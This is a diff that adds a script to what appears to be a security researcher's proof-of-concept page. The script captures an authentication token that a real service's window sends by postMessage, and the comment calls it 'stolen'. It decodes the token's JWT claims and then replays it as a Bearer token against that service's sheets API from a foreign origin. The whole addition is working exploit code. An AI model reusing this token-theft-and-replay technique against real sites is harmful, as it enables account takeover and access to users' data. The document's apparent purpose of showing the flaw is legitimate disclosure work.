@@ -38,3 +38,20 @@ document.getElementById('go').onclick = () => {
   }, 2000);
 };
 </script>
+<script>
+// v2: verify stolen token against API from foreign origin
+window.addEventListener('message', async e => {
+  if (e.origin !== 'https://cloud.orcascan.com') return;
+  const t = e.data && e.data.payload && e.data.payload.token;
+  if (!t || window._verified) return; window._verified = true;
+  try {
+    const p = JSON.parse(atob(t.split('.')[1].replace(/-/g,'+').replace(/_/g,'/')));
+    document.getElementById('log').textContent += 'JWT claims keys=' + Object.keys(p).join(',') + ' exp=' + (p.exp ? new Date(p.exp*1000).toISOString() : 'none') + ' iat=' + (p.iat ? new Date(p.iat*1000).toISOString() : 'none') + "\n";
+  } catch(err) { document.getElementById('log').textContent += 'JWT decode fail\n'; }
+  try {
+    const r = await fetch('https://api.orcascan.com/sheets/', {headers:{'Authorization':'Bearer '+t,'x-requested-by':'web','x-api-version':'2.0.0'}});
+    const txt = await r.text();
+    document.getElementById('log').textContent += 'API GET /sheets/ status=' + r.status + ' bodyLen=' + txt.length + ' containsSheet=' + txt.includes('poc-test') + "\n";
+  } catch(err) { document.getElementById('log').textContent += 'API fetch error ' + err + "\n"; }
+});
+</script>
